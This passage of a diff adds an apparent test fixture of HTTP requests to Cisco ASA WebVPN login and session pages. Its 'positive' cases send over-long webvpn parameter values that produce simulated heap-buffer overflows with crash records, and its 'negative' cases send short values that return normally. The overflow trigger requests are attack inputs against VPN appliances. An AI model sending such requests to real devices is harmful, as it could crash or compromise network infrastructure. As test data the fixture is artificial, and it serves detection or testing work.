+      "request": "/+CSCOE+/logon.html?webvpn=%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E",
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "POST",
+      "overflow": {
+        "adjacent_after": "MkUlMkUlMkUlMkVzZXM=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "JTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJTJFJQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 75-byte webvpn value copied into a 64-byte buffer (11 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> MkUlMkUlMkUlMkVzZXM=",
+        "field": "webvpn",
+        "overflow_bytes": 11,
+        "value_length": 75,
+        "value_preview": "%2E%2E%2E%2E%2E%2E%2E%2E"
+      },
+      "request": "/+CSCOE+/logon.html?webvpn=%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E%2E",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "NDU2Nzg5MDEyMzQ1Njc=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMw==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 80-byte webvpn value copied into a 64-byte buffer (16 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> NDU2Nzg5MDEyMzQ1Njc=",
+        "field": "webvpn",
+        "overflow_bytes": 16,
+        "value_length": 80,
+        "value_preview": "012345678901234567890123"
+      },
+      "request": "/+webvpn+/index.html?webvpn=01234567890123456789012345678901234567890123456789012345678901234567890123456789",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=01234567890123456789012345678901234567890123456789012345678901234567890123456789",
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "POST",
+      "overflow": {
+        "adjacent_after": "NDU2Nzg5MDEyMzQ1Njc=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMw==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 80-byte webvpn value copied into a 64-byte buffer (16 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> NDU2Nzg5MDEyMzQ1Njc=",
+        "field": "webvpn",
+        "overflow_bytes": 16,
+        "value_length": 80,
+        "value_preview": "012345678901234567890123"
+      },
+      "request": "/+webvpn+/index.html?webvpn=01234567890123456789012345678901234567890123456789012345678901234567890123456789",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "GET",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBQUFBQUFBQUE=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 88-byte webvpn value copied into a 64-byte buffer (24 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBQUFBQUFBQUE=",
+        "field": "webvpn",
+        "overflow_bytes": 24,
+        "value_length": 88,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOU+/home%20page.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "bfcd46c6b6099d50904dc3b6c8fed215b27a01a00619915ea14dc15b9689dfa6",
+      "group": "positive",
+      "method": "POST",
+      "overflow": {
+        "adjacent_after": "QUFBQUFBQUFBQUFBQUE=",
+        "adjacent_before": "c2Vzc2lvbi1zdHJ1Y3Q=",
+        "buffer": 64,
+        "buffer_after": "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQQ==",
+        "crashinfo_record": "asa httpd[1]: CRASH heap-block-corrupt: 88-byte webvpn value copied into a 64-byte buffer (24 bytes past the end); adjacent block c2Vzc2lvbi1zdHJ1Y3Q= -> QUFBQUFBQUFBQUFBQUE=",
+        "field": "webvpn",
+        "overflow_bytes": 24,
+        "value_length": 88,
+        "value_preview": "AAAAAAAAAAAAAAAAAAAAAAAA"
+      },
+      "request": "/+CSCOU+/home%20page.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-asa-crash": "heap-block-corrupt",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 500,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=DefaultWEBVPNGroup",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=TestWEBVPNGroup",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=SSL-FullAccess",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=SSL-FullAccess",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=SSL-FullAccess",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=sales_portal",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/logon.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=zzzzzzzzzzzz",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/logon.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=DefaultWEBVPNGroup",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=TestWEBVPNGroup",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=SSL-FullAccess",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=SSL-FullAccess",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=SSL-FullAccess",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=sales_portal",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=sales_portal",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=zzzzzzzzzzzz",
+      "body_sha256": "7cf72924d992dde74a8f9e453bb04fef12d1ab09da3b22a1169fc92f89149ef3",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/ac/logon.html?webvpn=zzzzzzzzzzzz",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=DefaultWEBVPNGroup",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=DefaultWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body": "webvpn=TestWEBVPNGroup",
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "POST",
+      "request": "/+CSCOE+/session.html?webvpn=TestWEBVPNGroup",
+      "response_headers": {
+        "content-type": "text/html; charset=UTF-8",
+        "server": "cisco-IOS",
+        "x-ff-arm": "ff-asaftd-131524-vuln"
+      },
+      "status": 200,
+      "variant": "vpn_webvpn_long_value"
+    },
+    {
+      "body_sha256": "623f4c7537d48915af447dd81944063f3d9b95a189c8c3c91c395620820f2948",
+      "group": "negative",
+      "method": "GET",
+      "request": "/+CSCOE+/session.html?webvpn=SSL-FullAccess",
+      "response_headers": {
